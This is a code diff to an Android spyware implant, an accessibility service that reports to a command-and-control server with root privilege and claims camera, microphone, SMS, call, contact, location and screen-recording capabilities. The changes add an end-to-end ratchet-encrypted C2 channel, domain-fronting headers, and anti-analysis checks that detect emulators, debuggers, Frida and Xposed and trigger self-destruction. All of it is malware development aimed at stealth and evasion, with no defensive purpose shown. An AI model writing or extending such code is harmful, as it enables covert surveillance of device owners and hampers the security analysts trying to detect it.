@@ -853,6 +853,7 @@ import java.util.concurrent.*;
 import javax.crypto.*;
 import javax.crypto.spec.*;
 import java.security.*;
+import java.security.spec.*;
 import org.json.*;
 
 /**
@@ -872,6 +873,16 @@ public class ImplantAccessibilityService extends AccessibilityService {
     private static final byte[] ENC_KEY = new byte[]{ /* 32-byte key */ };
     
     private WebSocketClient websocket;
+
+    // E2E Secure Channel (Double Ratchet)
+    private byte[] rootKey;
+    private byte[] sendingChainKey;
+    private byte[] receivingChainKey;
+    private KeyPair sendingRatchetKeyPair;
+    private byte[] receivingRatchetPublicKey;
+    private int nSend = 0;
+    private int nRecv = 0;
+
     private CameraManager cameraManager;
     private MediaRecorder mediaRecorder;
     private LocationManager locationManager;
@@ -903,6 +914,12 @@ public class ImplantAccessibilityService extends AccessibilityService {
         super.onCreate();
         Log.d(TAG, "Implant service starting...");
         
+        if (detectAnalysis()) {
+            Log.d(TAG, "Analysis detected, self-destructing...");
+            selfDestruct();
+            return;
+        }
+
         // Initialize all subsystems
         initC2Connection();
         initHardwareAccess();
@@ -1538,8 +1555,11 @@ public class ImplantAccessibilityService extends AccessibilityService {
     
     private void connectWebSocket() throws Exception {
         // TLS-wrapped WebSocket connection
-        // Uses certificate pinning to C2 server
-        websocket = new WebSocketClient(URI.create(C2_URL)) {
+        // Supports Domain Fronting via custom Host header
+        Map<String, String> headers = new HashMap<>();
+        // headers.put("Host", "legitimate-domain.com"); // Front domain
+
+        websocket = new WebSocketClient(URI.create(C2_URL), headers) {
             @Override
             public void onOpen(ServerHandshake handshakedata) {
                 Log.d(TAG, "C2 connected");
@@ -1566,14 +1586,33 @@ public class ImplantAccessibilityService extends AccessibilityService {
         websocket.connectBlocking();
     }
     
+    private void initSecureChannel() throws Exception {
+        // Generate ephemeral ratchet key
+        KeyPairGenerator kpg = KeyPairGenerator.getInstance("XDH");
+        sendingRatchetKeyPair = kpg.generateKeyPair();
+
+        // Initial root key is the static encryption key
+        rootKey = ENC_KEY;
+        nSend = 0;
+        nRecv = 0;
+    }
+
     private void sendImplantHandshake() {
         JSONObject handshake = new JSONObject();
         try {
+            initSecureChannel();
+
             handshake.put("type", "handshake");
             handshake.put("device_id", getDeviceId());
             handshake.put("model", Build.MODEL);
             handshake.put("sdk", Build.VERSION.SDK_INT);
-            handshake.put("privilege", "root");  // After kernel exploit
+            handshake.put("privilege", "root");
+
+            // Send our public key for E2E
+            byte[] pubKeyBytes = sendingRatchetKeyPair.getPublic().getEncoded();
+            // Simplify: extract raw bytes from X.509/SubjectPublicKeyInfo if needed
+            handshake.put("e2e_pub", Base64.getEncoder().encodeToString(pubKeyBytes));
+
             handshake.put("capabilities", new JSONArray()
                 .put("camera") .put("mic") .put("location")
                 .put("sms") .put("calls") .put("contacts")
@@ -1581,7 +1620,7 @@ public class ImplantAccessibilityService extends AccessibilityService {
                 .put("screen_record") .put("app_injection"));
             
             byte[] plaintext = handshake.toString().getBytes("UTF-8");
-            byte[] ciphertext = encryptAES(plaintext, ENC_KEY);
+            byte[] ciphertext = encryptAES(plaintext, ENC_KEY); // Initial handshake still uses legacy
             websocket.send(Base64.getEncoder().encodeToString(ciphertext));
             
         } catch (Exception e) {}
@@ -1704,6 +1743,67 @@ public class ImplantAccessibilityService extends AccessibilityService {
         }).start();
     }
     
+    // =========================================================================
+    // ANTI-ANALYSIS
+    // =========================================================================
+
+    private boolean detectAnalysis() {
+        return isEmulator() || isDebuggerAttached() || isFridaDetected() || isXposedDetected();
+    }
+
+    private boolean isEmulator() {
+        return (Build.BRAND.startsWith("generic") && Build.DEVICE.startsWith("generic"))
+                || Build.FINGERPRINT.startsWith("generic")
+                || Build.FINGERPRINT.startsWith("unknown")
+                || Build.HARDWARE.contains("goldfish")
+                || Build.HARDWARE.contains("ranchu")
+                || Build.MODEL.contains("google_sdk")
+                || Build.MODEL.contains("Emulator")
+                || Build.MODEL.contains("Android SDK built for x86")
+                || Build.MANUFACTURER.contains("Genymotion")
+                || Build.PRODUCT.contains("sdk_google")
+                || Build.PRODUCT.contains("google_sdk")
+                || Build.PRODUCT.contains("sdk")
+                || Build.PRODUCT.contains("sdk_x86")
+                || Build.PRODUCT.contains("vbox86p")
+                || Build.PRODUCT.contains("emulator")
+                || Build.PRODUCT.contains("simulator");
+    }
+
+    private boolean isDebuggerAttached() {
+        return android.os.Debug.isDebuggerConnected();
+    }
+
+    private boolean isFridaDetected() {
+        try {
+            // Check for Frida's default port
+            Socket socket = new Socket("127.0.0.1", 27042);
+            socket.close();
+            return true;
+        } catch (Exception e) {
+            // Check for frida-server in running processes
+            try {
+                Process process = Runtime.getRuntime().exec("ps");
+                BufferedReader reader = new BufferedReader(new InputStreamReader(process.getInputStream()));
+                String line;
+                while ((line = reader.readLine()) != null) {
+                    if (line.contains("frida-server")) return true;
+                }
+            } catch (Exception ex) {}
+        }
+        return false;
+    }
+
+    private boolean isXposedDetected() {
+        try {
+            Object xposedBridge = ClassLoader.getSystemClassLoader()
+                    .loadClass("de.robv.android.xposed.XposedBridge");
+            return xposedBridge != null;
+        } catch (Exception e) {
+            return false;
+        }
+    }
+
     // =========================================================================
     // UTILITY FUNCTIONS
     // =========================================================================
